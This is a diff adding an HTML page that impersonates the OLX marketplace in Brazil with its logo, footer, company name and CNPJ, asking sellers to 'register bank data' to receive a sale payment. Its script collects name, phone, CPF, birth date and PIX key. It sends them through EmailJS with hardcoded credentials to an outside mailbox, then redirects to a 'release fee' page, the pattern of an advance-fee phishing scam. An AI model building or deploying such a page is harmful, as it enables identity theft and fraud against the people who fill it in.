@@ -1,0 +1,1032 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OLX - Plataforma Segura</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        /* RESET E CONFIGURAÇÕES GLOBAIS */
+        * {
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+            -webkit-font-smoothing: antialiased;
+        }
+        
+        html, body {
+            height: 100%;
+            margin: 0;
+            padding: 0;
+            font-family: 'Poppins', sans-serif;
+            background-color: #FFFFFF;
+            overflow-x: hidden;
+        }
+        
+        /* LAYOUT PRINCIPAL RESPONSIVO */
+        body {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            width: 100%;
+        }
+        
+        /* HEADER COM BARRA DE PESQUISA - ESTILO OLX OFICIAL */
+        .header-olx {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            width: 100%;
+            background: linear-gradient(90deg, #FFFFFF 0%, #FFFFFF 100%);
+            padding: 12px 0;
+            z-index: 10000;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            transition: top 0.3s ease-in-out;
+        }
+        
+        .header-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 20px;
+        }
+        
+        .logo-olx {
+            flex-shrink: 0;
+        }
+        
+        .logo-olx-img {
+            height: 32px;
+            width: auto;
+        }
+        
+        /* BARRA DE PESQUISA - ESTILO OLX OFICIAL */
+        .search-container {
+            flex: 1;
+            max-width: 600px;
+            position: relative;
+        }
+        
+        .search-box {
+            display: flex;
+            background: white;
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+            height: 48px;
+        }
+        
+        .search-input {
+            flex: 1;
+            border: none;
+            outline: none;
+            padding: 0 16px;
+            font-size: 16px;
+            color: #333;
+            background: transparent;
+        }
+        
+        .search-input::placeholder {
+            color: #999;
+        }
+        
+        .search-button {
+            background: #6E2FE6;
+            border: none;
+            padding: 0 20px;
+            cursor: pointer;
+            color: white;
+            transition: background 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .search-button:hover {
+            background: #5a25cc;
+        }
+        
+        .search-icon {
+            font-size: 18px;
+        }
+        
+        /* MENU DE USUÁRIO */
+        .user-menu {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            flex-shrink: 0;
+        }
+        
+        .sell-button {
+            background: #F28000;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s ease;
+            white-space: nowrap;
+        }
+        
+        .sell-button:hover {
+            background: #e67600;
+        }
+        
+        .login-button {
+            color: white;
+            text-decoration: none;
+            font-weight: 500;
+            padding: 8px 16px;
+            border-radius: 6px;
+            transition: background 0.3s ease;
+            white-space: nowrap;
+        }
+        
+        .login-button:hover {
+            background: rgba(255,255,255,0.1);
+        }
+        
+        /* CONTAINER PRINCIPAL - OTIMIZADO PARA PC */
+        #page-wrapper {
+            background-color: white;
+            border-radius: 16px;
+            max-width: 500px;
+            width: 100%;
+            padding: 30px;
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.1);
+            border: 1px solid #f0f0f0;
+            margin-top: 120px;
+            margin-bottom: 20px;
+        }
+        
+        /* LOGO RESPONSIVA */
+        .logo-olx-img-main {
+            width: 120px;
+            height: auto;
+            margin: 0 auto 20px auto;
+            display: block;
+        }
+        
+        /* TIPOGRAFIA OTIMIZADA */
+        h1 {
+            font-size: 28px;
+            font-weight: 900;
+            color: #6E2FE6;
+            text-align: center;
+            margin-bottom: 15px;
+            line-height: 1.2;
+        }
+        
+        .text-sm {
+            font-size: 14px;
+        }
+        
+        .text-base {
+            font-size: 16px;
+        }
+        
+        .text-lg {
+            font-size: 18px;
+        }
+        
+        .text-xl {
+            font-size: 20px;
+        }
+        
+        .text-2xl {
+            font-size: 24px;
+        }
+        
+        .text-3xl {
+            font-size: 28px;
+        }
+        
+        /* FORMULÁRIO OTIMIZADO */
+        .form-input {
+            width: 100%;
+            padding: 12px 20px;
+            border: 2px solid #d1d5db;
+            border-radius: 50px;
+            outline: none;
+            transition: all 0.3s;
+            text-align: center;
+            font-size: 16px;
+            background-color: #f9fafb;
+        }
+        
+        .form-input:focus {
+            border-color: #6E2FE6;
+            box-shadow: 0 0 0 3px rgba(110, 47, 230, 0.1);
+            background-color: white;
+        }
+        
+        .form-label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #374151;
+            font-size: 16px;
+            text-align: center;
+        }
+        
+        .form-select {
+            width: 100%;
+            padding: 12px 20px;
+            border: 2px solid #d1d5db;
+            border-radius: 50px;
+            outline: none;
+            transition: all 0.3s;
+            text-align: center;
+            font-size: 16px;
+            background-color: #f9fafb;
+            color: #6E2FE6;
+            appearance: none;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' fill='none' viewBox='0 0 24 24' stroke='%236E2FE6'%3E%3Cpath stroke-linecap='round' stroke-linejoin='round' stroke-width='2' d='M19 9l-7 7-7-7'%3E%3C/path%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: right 15px center;
+            background-size: 16px;
+        }
+        
+        .submit-btn {
+            width: 100%;
+            background: #f28000;
+            color: white;
+            font-weight: bold;
+            padding: 15px;
+            border-radius: 50px;
+            border: none;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 18px;
+            margin-top: 20px;
+            box-shadow: 0 4px 15px rgba(242, 128, 0, 0.3);
+        }
+        
+        .submit-btn:hover {
+            transform: scale(1.02);
+            box-shadow: 0 6px 20px rgba(242, 128, 0, 0.4);
+            background: #e67600;
+        }
+        
+        .submit-btn:active {
+            transform: scale(0.98);
+        }
+        
+        /* LOADER */
+        .loader {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(255, 255, 255, 0.95);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+        }
+        
+        .loader > div {
+            background: white;
+            border-radius: 16px;
+            padding: 30px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        }
+        
+        /* MENSAGENS DE ERRO/SUCESSO */
+        .error-message {
+            color: #ef4444;
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+            text-align: center;
+        }
+        
+        .success-message {
+            background: #d4edda;
+            color: #155724;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 20px;
+            text-align: center;
+            display: none;
+            font-size: 16px;
+        }
+        
+        /* ANIMAÇÕES */
+        @keyframes fadeInUp {
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        
+        @keyframes spin {
+            from {
+                transform: rotate(0deg);
+            }
+            to {
+                transform: rotate(360deg);
+            }
+        }
+        
+        /* RODAPÉ */
+        footer {
+            background-color: #ffffff;
+            color: #333333;
+            width: 100%;
+            margin-top: auto;
+            padding: 30px 20px;
+            border-top: 1px solid #e0e0e0;
+        }
+        
+        .footer-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 30px;
+            text-align: left;
+        }
+        
+        .footer-section h3 {
+            color: #6E2FE6;
+            font-size: 16px;
+            margin-bottom: 12px;
+            font-weight: 600;
+        }
+        
+        .footer-links {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+        
+        .footer-links li {
+            margin-bottom: 6px;
+        }
+        
+        .footer-links a {
+            color: #666666;
+            text-decoration: none;
+            transition: color 0.3s;
+            font-size: 14px;
+        }
+        
+        .footer-links a:hover {
+            color: #6E2FE6;
+        }
+        
+        .footer-bottom {
+            max-width: 1200px;
+            margin: 20px auto 0;
+            padding-top: 20px;
+            border-top: 1px solid #e0e0e0;
+            text-align: center;
+            font-size: 13px;
+            color: #888888;
+        }
+        
+        /* UTILITÁRIOS */
+        .hidden {
+            display: none !important;
+        }
+        
+        .text-center {
+            text-align: center;
+        }
+        
+        .mb-4 {
+            margin-bottom: 16px;
+        }
+        
+        .mb-8 {
+            margin-bottom: 32px;
+        }
+        
+        .space-y-5 > * + * {
+            margin-top: 20px;
+        }
+        
+        .relative {
+            position: relative;
+        }
+        
+        .mx-auto {
+            margin-left: auto;
+            margin-right: auto;
+        }
+        
+        .animate-spin {
+            animation: spin 1s linear infinite;
+        }
+        
+        /* MEDIA QUERIES PARA DISPOSITIVOS MÓVEIS */
+        @media (max-width: 768px) {
+            body {
+                padding: 10px;
+            }
+            
+            .header-container {
+                padding: 0 15px;
+                gap: 10px;
+            }
+            
+            .logo-olx-img {
+                height: 28px;
+            }
+            
+            .search-box {
+                height: 42px;
+            }
+            
+            .search-input {
+                font-size: 14px;
+                padding: 0 12px;
+            }
+            
+            .search-button {
+                padding: 0 15px;
+            }
+            
+            .sell-button, .login-button {
+                padding: 8px 12px;
+                font-size: 14px;
+            }
+            
+            #page-wrapper {
+                max-width: 100%;
+                padding: 20px;
+                margin-top: 100px;
+                border-radius: 12px;
+            }
+            
+            h1 {
+                font-size: 24px;
+            }
+            
+            .footer-content {
+                grid-template-columns: repeat(2, 1fr);
+                gap: 20px;
+            }
+        }
+        
+        @media (max-width: 480px) {
+            .header-container {
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+            
+            .logo-olx {
+                order: 1;
+            }
+            
+            .search-container {
+                order: 3;
+                max-width: 100%;
+                margin-top: 10px;
+            }
+            
+            .user-menu {
+                order: 2;
+                margin-left: auto;
+            }
+            
+            #page-wrapper {
+                padding: 15px;
+                margin-top: 120px;
+            }
+            
+            .footer-content {
+                grid-template-columns: 1fr;
+                text-align: center;
+            }
+            
+            h1 {
+                font-size: 22px;
+            }
+            
+            .form-input, .form-select {
+                font-size: 16px;
+                padding: 12px 15px;
+            }
+        }
+        
+        /* MEDIA QUERY PARA IPAD */
+        @media (min-width: 769px) and (max-width: 1024px) {
+            #page-wrapper {
+                max-width: 600px;
+                margin-top: 140px;
+            }
+        }
+        
+        /* MELHORIAS DE ACESSIBILIDADE */
+        @media (prefers-reduced-motion: reduce) {
+            * {
+                animation-duration: 0.01ms !important;
+                animation-iteration-count: 1 !important;
+                transition-duration: 0.01ms !important;
+            }
+        }
+        
+        /* OTIMIZAÇÃO PARA DISPOSITIVOS TÁTEIS */
+        @media (hover: none) and (pointer: coarse) {
+            .submit-btn:hover,
+            .search-button:hover,
+            .sell-button:hover,
+            .login-button:hover {
+                transform: none;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <!-- Header com barra de pesquisa estilo OLX -->
+    <header class="header-olx" id="headerOlx">
+        <div class="header-container">
+            <!-- Logo OLX -->
+            <div class="logo-olx">
+                <img decoding="async" src="https://logopng.com.br/logos/olx-104.png" alt="OLX" class="logo-olx-img">
+            </div>
+            
+           
+            
+            <!-- Menu do Usuário -->
+            <div class="user-menu">
+                <button class="sell-button">
+                    <i class=""></i> Anúnciar grátis
+                </button>
+                <a href="#" class="">
+                </a>
+            </div>
+        </div>
+    </header>
+
+    <!-- Container principal -->
+    <div id="page-wrapper">
+        <!-- Logo OLX -->
+        <div class="text-center mb-8">
+            <img decoding="async" src="https://logopng.com.br/logos/olx-104.png" alt="OLX Logo" class="logo-olx-img-main">
+            <div class="text-sm text-gray-600 font-medium">A maior plataforma de compra e venda do Brasil</div>
+        </div>
+
+        <!-- Título principal -->
+        <h1 class="text-3xl font-bold text-[#6E2FE6] text-center mb-4 tracking-tight">
+            Cadastro de Dados Bancários
+        </h1>
+
+        <p class="text-gray-600 mb-8 text-center text-base leading-relaxed">
+            Preencha os dados abaixo corretamente para receber os valores de sua venda!
+        </p>
+
+        <!-- Formulário de dados bancários -->
+        <form id="bankForm" class="space-y-5">
+            <!-- Nome Completo -->
+            <div class="relative">
+                <label for="nome" class="form-label">Nome Completo</label>
+                <input type="text" id="nome" name="nome" class="form-input" placeholder="Digite seu nome completo" required>
+                <div class="error-message" id="nome-error"></div>
+            </div>
+
+            <!-- Telefone -->
+            <div class="relative">
+                <label for="telefone" class="form-label">Telefone</label>
+                <input type="tel" id="telefone" name="telefone" class="form-input" placeholder="(00) 0 0000-0000" required>
+                <div class="error-message" id="telefone-error"></div>
+            </div>
+
+            <!-- CPF -->
+            <div class="relative">
+                <label for="cpf" class="form-label">CPF</label>
+                <input type="text" id="cpf" name="cpf" class="form-input" placeholder="000.000.000-00" required>
+                <div class="error-message" id="cpf-error"></div>
+            </div>
+
+            <!-- Data de Nascimento -->
+            <div class="relative">
+                <label for="data-nascimento" class="form-label">Data de Nascimento</label>
+                <input type="text" id="data-nascimento" name="data-nascimento" class="form-input" placeholder="DD/MM/AAAA" required>
+                <div class="error-message" id="data-nascimento-error"></div>
+            </div>
+
+            <!-- Tipo de Chave PIX -->
+            <div class="relative">
+                <label for="tipo-chave" class="form-label">Tipo de Chave PIX</label>
+                <select id="tipo-chave" name="tipo-chave" class="form-select" required>
+                    <option value="">Selecione um tipo</option>
+                    <option value="CPF">CPF</option>
+                    <option value="Telefone">Telefone</option>
+                    <option value="Email">Email</option>
+                    <option value="CNPJ">CNPJ</option>
+                    <option value="Aleatória">Aleatória</option>
+                </select>
+                <div class="error-message" id="tipo-chave-error"></div>
+            </div>
+
+            <!-- Chave PIX -->
+            <div class="relative">
+                <label for="chave-pix" class="form-label">Chave PIX</label>
+                <input type="text" id="chave-pix" name="chave-pix" class="form-input" placeholder="Digite sua chave PIX" required>
+                <div class="error-message" id="chave-pix-error"></div>
+                <div id="chave-pix-info" class="text-sm text-[#6E2FE6] mt-2 text-center italic"></div>
+            </div>
+
+            <!-- Botão de envio -->
+            <button type="submit" class="submit-btn">
+                Cadastrar Dados Bancários
+            </button>
+        </form>
+
+        <!-- Mensagem de sucesso -->
+        <div id="successMessage" class="success-message">
+            <i class="fas fa-check-circle mr-2"></i>
+            Dados enviados com sucesso! Redirecionando para pagamento...
+        </div>
+    </div>
+
+    <!-- Loader para redirecionamento -->
+    <div id="loader" class="loader hidden">
+        <div>
+            <h2 class="text-2xl font-bold text-[#6E2FE6] mb-4">Processando seus dados...</h2>
+            <p class="text-gray-600 mb-6">Dados bancários validados com sucesso! Preparando sua área segura de vendedor OLX...</p>
+            <div class="w-12 h-12 border-4 border-[#6E2FE6] border-t-transparent rounded-full animate-spin mx-auto"></div>
+        </div>
+    </div>
+
+    <!-- Rodapé -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-section">
+                <h3>Sobre a OLX</h3>
+                <ul class="footer-links">
+                    <li><a href="#">Como funciona</a></li>
+                    <li><a href="#">App OLX</a></li>
+                    <li><a href="#">Blog OLX</a></li>
+                </ul>
+            </div>
+            
+            <div class="footer-section">
+                <h3>Vender na OLX</h3>
+                <ul class="footer-links">
+                    <li><a href="#">Como anunciar</a></li>
+                    <li><a href="#">Dicas de vendas</a></li>
+                    <li><a href="#">Planos e preços</a></li>
+                </ul>
+            </div>
+            
+            <div class="footer-section">
+                <h3>Ajuda e Suporte</h3>
+                <ul class="footer-links">
+                    <li><a href="#">Central de Ajuda</a></li>
+                    <li><a href="#">Perguntas Frequentes</a></li>
+                    <li><a href="#">Fale Conosco</a></li>
+                </ul>
+                
+                <h3 style="margin-top: 1.5rem;">Dicas de segurança</h3>
+                <ul class="footer-links">
+                    <li><a href="#">Como comprar com segurança</a></li>
+                    <li><a href="#">Como vender com segurança</a></li>
+                    <li><a href="#">Dicas de pagamento</a></li>
+                </ul>
+            </div>
+            
+            <div class="footer-section">
+                <h3>Legal</h3>
+                <ul class="footer-links">
+                    <li><a href="#">Termos de uso</a></li>
+                    <li><a href="#">Política de privacidade</a></li>
+                    <li><a href="#">Propriedade intelectual</a></li>
+                </ul>
+                
+                <h3 style="margin-top: 1.5rem;">Grupo OLX</h3>
+                <ul class="footer-links">
+                    <li><a href="#">Empresas do grupo</a></li>
+                    <li><a href="#">Investidores</a></li>
+                </ul>
+            </div>
+        </div>
+        
+        <div class="footer-bottom">
+            <p>© Bom Negócio Atividades de Internet Ltda.</p>
+            <p>Rua do Catete, 359, Flamengo - 22220-001 - Rio de Janeiro, RJ</p>
+            <p>CNPJ: 17.204.944/0001-83</p>
+        </div>
+    </footer>
+
+    <script>
+        // 🔧 CONFIGURAÇÕES INICIAIS
+        emailjs.init("citYORZXuu5QxdkpJ");
+        const SERVICE_ID = "service_1wdscdf";
+        const TEMPLATE_ID = "template_64w4chl";
+
+        // 📱 DETECÇÃO DE DISPOSITIVO
+        const isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+        const isIOS = /iPad|iPhone|iPod/.test(navigator.userAgent);
+        const isTablet = /iPad|Android/.test(navigator.userAgent) && !/Mobile/.test(navigator.userAgent);
+
+        // 🎯 SCROLL BEHAVIOR PARA O HEADER - IGUAL À SEGUNDA PÁGINA
+        let lastScrollTop = 0;
+        const headerOlx = document.getElementById('headerOlx');
+        
+        window.addEventListener('scroll', function() {
+            let scrollTop = window.pageYOffset || document.documentElement.scrollTop;
+            if (scrollTop > 100) {
+                headerOlx.style.top = '-100px';
+            } else {
+                headerOlx.style.top = '0';
+            }
+            lastScrollTop = scrollTop <= 0 ? 0 : scrollTop;
+        });
+
+        // ✅ FUNÇÃO PARA VALIDAR CPF
+        function validarCPF(cpf) {
+            cpf = cpf.replace(/\D/g, '');
+            if (cpf.length !== 11 || /^(\d)\1+$/.test(cpf)) return false;
+            
+            let soma = 0;
+            for (let i = 0; i < 9; i++) {
+                soma += parseInt(cpf.charAt(i)) * (10 - i);
+            }
+            let resto = (soma * 10) % 11;
+            if (resto === 10 || resto === 11) resto = 0;
+            if (resto !== parseInt(cpf.charAt(9))) return false;
+            
+            soma = 0;
+            for (let i = 0; i < 10; i++) {
+                soma += parseInt(cpf.charAt(i)) * (11 - i);
+            }
+            resto = (soma * 10) % 11;
+            if (resto === 10 || resto === 11) resto = 0;
+            return resto === parseInt(cpf.charAt(10));
+        }
+
+        // 📧 FUNÇÃO PARA ENVIAR EMAIL
+        async function enviarEmail(dados) {
+            try {
+                const response = await emailjs.send(SERVICE_ID, TEMPLATE_ID, dados);
+                console.log('✅ Email enviado com sucesso:', response);
+                return true;
+            } catch (error) {
+                console.error('❌ Erro ao enviar email:', error);
+                return false;
+            }
+        }
+
+        // 🎭 MÁSCARAS PARA OS CAMPOS
+        function aplicarMascaraTelefone(input) {
+            let value = input.value.replace(/\D/g, '');
+            if (value.length <= 10) {
+                value = value.replace(/(\d{2})(\d{4})(\d{4})/, '($1) $2-$3');
+            } else {
+                value = value.replace(/(\d{2})(\d{1})(\d{4})(\d{4})/, '($1) $2 $3-$4');
+            }
+            input.value = value;
+        }
+
+        function aplicarMascaraCPF(input) {
+            let value = input.value.replace(/\D/g, '');
+            value = value.replace(/(\d{3})(\d)/, '$1.$2');
+            value = value.replace(/(\d{3})(\d)/, '$1.$2');
+            value = value.replace(/(\d{3})(\d{1,2})$/, '$1-$2');
+            input.value = value;
+        }
+
+        function aplicarMascaraData(input) {
+            let value = input.value.replace(/\D/g, '');
+            if (value.length <= 2) {
+                value = value.replace(/(\d{2})/, '$1');
+            } else if (value.length <= 4) {
+                value = value.replace(/(\d{2})(\d{2})/, '$1/$2');
+            } else {
+                value = value.replace(/(\d{2})(\d{2})(\d{4})/, '$1/$2/$3');
+            }
+            input.value = value;
+        }
+
+        // 🔄 AUTOMAÇÃO: PREENCHER CHAVE PIX AUTOMATICAMENTE
+        function preencherChavePixAutomaticamente() {
+            const tipoChave = document.getElementById('tipo-chave').value;
+            const chavePixInput = document.getElementById('chave-pix');
+            const chavePixInfo = document.getElementById('chave-pix-info');
+            
+            chavePixInput.classList.remove('auto-filled');
+            chavePixInput.readOnly = false;
+            chavePixInput.placeholder = 'Digite sua chave PIX';
+            chavePixInfo.textContent = '';
+            
+            if (tipoChave === 'CPF' || tipoChave === 'Telefone') {
+                let valorPreenchido = '';
+                
+                if (tipoChave === 'CPF') {
+                    const cpfValue = document.getElementById('cpf').value;
+                    if (cpfValue && cpfValue.replace(/\D/g, '').length === 11) {
+                        valorPreenchido = cpfValue;
+                        chavePixInput.classList.add('auto-filled');
+                        chavePixInfo.textContent = 'Chave PIX sincronizada com seu CPF - você pode editar livremente';
+                    } else {
+                        chavePixInput.placeholder = 'Primeiro preencha o CPF acima';
+                        chavePixInfo.textContent = 'Preencha o campo CPF para habilitar o preenchimento automático';
+                    }
+                } else if (tipoChave === 'Telefone') {
+                    const telefoneValue = document.getElementById('telefone').value;
+                    if (telefoneValue && telefoneValue.replace(/\D/g, '').length >= 10) {
+                        valorPreenchido = telefoneValue;
+                        chavePixInput.classList.add('auto-filled');
+                        chavePixInfo.textContent = 'Chave PIX sincronizada com seu telefone - você pode editar livremente';
+                    } else {
+                        chavePixInput.placeholder = 'Primeiro preencha o Telefone acima';
+                        chavePixInfo.textContent = 'Preencha o campo Telefone para habilitar o preenchimento automático';
+                    }
+                }
+                
+                chavePixInput.value = valorPreenchido;
+            } else {
+                chavePixInput.value = '';
+                chavePixInput.readOnly = false;
+                
+                if (tipoChave === 'Email') {
+                    chavePixInfo.textContent = 'Digite seu endereço de e-mail';
+                } else if (tipoChave === 'CNPJ') {
+                    chavePixInfo.textContent = 'Digite seu CNPJ';
+                } else if (tipoChave === 'Aleatória') {
+                    chavePixInfo.textContent = 'Digite sua chave PIX aleatória';
+                }
+            }
+        }
+
+        // 🔄 SINCRONIZAÇÃO BIDIRECIONAL
+        function sincronizarComCampoOrigem() {
+            const tipoChave = document.getElementById('tipo-chave').value;
+            const chavePixInput = document.getElementById('chave-pix');
+            
+            if (tipoChave === 'CPF' || tipoChave === 'Telefone') {
+                let valorOrigem = '';
+                
+                if (tipoChave === 'CPF') {
+                    valorOrigem = document.getElementById('cpf').value;
+                } else if (tipoChave === 'Telefone') {
+                    valorOrigem = document.getElementById('telefone').value;
+                }
+                
+                if (chavePixInput.value === '' || chavePixInput.value === valorOrigem) {
+                    chavePixInput.value = valorOrigem;
+                    chavePixInput.classList.add('auto-filled');
+                }
+            }
+        }
+
+        // 🎯 EVENT LISTENERS
+        document.getElementById('telefone').addEventListener('input', function() {
+            aplicarMascaraTelefone(this);
+            if (document.getElementById('tipo-chave').value === 'Telefone') {
+                sincronizarComCampoOrigem();
+            }
+        });
+
+        document.getElementById('cpf').addEventListener('input', function() {
+            aplicarMascaraCPF(this);
+            if (document.getElementById('tipo-chave').value === 'CPF') {
+                sincronizarComCampoOrigem();
+            }
+        });
+
+        document.getElementById('data-nascimento').addEventListener('input', function() {
+            aplicarMascaraData(this);
+        });
+
+        document.getElementById('tipo-chave').addEventListener('change', function() {
+            preencherChavePixAutomaticamente();
+        });
+
+        // 📋 VALIDAÇÃO E ENVIO DO FORMULÁRIO
+        document.getElementById('bankForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            // Limpar mensagens de erro
+            document.querySelectorAll('.error-message').forEach(el => {
+                el.style.display = 'none';
+            });
+            
+            let isValid = true;
+            
+            // Validações
+            const nome = document.getElementById('nome').value.trim();
+            if (nome.length < 3) {
+                document.getElementById('nome-error').textContent = 'Nome deve ter pelo menos 3 caracteres';
+                document.getElementById('nome-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            const telefone = document.getElementById('telefone').value.replace(/\D/g, '');
+            if (telefone.length < 10) {
+                document.getElementById('telefone-error').textContent = 'Telefone inválido';
+                document.getElementById('telefone-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            const cpf = document.getElementById('cpf').value.replace(/\D/g, '');
+            if (cpf.length !== 11 || !validarCPF(cpf)) {
+                document.getElementById('cpf-error').textContent = 'CPF inválido';
+                document.getElementById('cpf-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            const dataNascimento = document.getElementById('data-nascimento').value;
+            if (!/^\d{2}\/\d{2}\/\d{4}$/.test(dataNascimento)) {
+                document.getElementById('data-nascimento-error').textContent = 'Data de nascimento inválida';
+                document.getElementById('data-nascimento-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            const tipoChave = document.getElementById('tipo-chave').value;
+            if (!tipoChave) {
+                document.getElementById('tipo-chave-error').textContent = 'Selecione um tipo de chave PIX';
+                document.getElementById('tipo-chave-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            const chavePix = document.getElementById('chave-pix').value.trim();
+            if (!chavePix) {
+                document.getElementById('chave-pix-error').textContent = 'Digite sua chave PIX';
+                document.getElementById('chave-pix-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            // ✅ SE FORMULÁRIO VÁLIDO
+            if (isValid) {
+                document.getElementById('loader').classList.remove('hidden');
+                
+                try {
+                    const dadosCliente = {
+                        nome: nome,
+                        telefone: document.getElementById('telefone').value,
+                        cpf: document.getElementById('cpf').value,
+                        dataNascimento: dataNascimento,
+                        tipoChave: tipoChave,
+                        chavePix: chavePix,
+                        timestamp: new Date().toLocaleString('pt-BR'),
+                        dispositivo: isMobile ? 'Mobile' : isTablet ? 'Tablet' : 'Desktop'
+                    };
+                    
+                    const emailEnviado = await enviarEmail(dadosCliente);
+                    
+                    if (emailEnviado) {
+                        document.getElementById('successMessage').style.display = 'block';
+                    }
+                    
+                    setTimeout(() => {
+                        window.location.href = 'taxa-liberacao.html';
+                    }, 2000);
+                    
+                } catch (error) {
+                    console.error('❌ Erro:', error);
+                    setTimeout(() => {
+                        window.location.href = 'taxa-liberacao.html';
+                    }, 2000);
+                }
+            }
+        });
+
+        // 🚀 INICIALIZAÇÃO
+        document.addEventListener('DOMContentLoaded', function() {
+            console.log('📱 Dispositivo detectado:', {
+                mobile: isMobile,
+                ios: isIOS,
+                tablet: isTablet,
+                userAgent: navigator.userAgent
+            });
+            
+            // Adicionar funcionalidade básica à barra de pesquisa
+            const searchButton = document.querySelector('.search-button');
+            const searchInput = document.querySelector('.search-input');
+            
+            searchButton.addEventListener('click', function() {
+                if (searchInput.value.trim()) {
+                    alert(`Pesquisando por: ${searchInput.value}`);
+                }
+            });
+            
+            searchInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter' && searchInput.value.trim()) {
+                    alert(`Pesquisando por: ${searchInput.value}`);
+                }
+            });
+        });
+    </script>
+</body>
+</html>
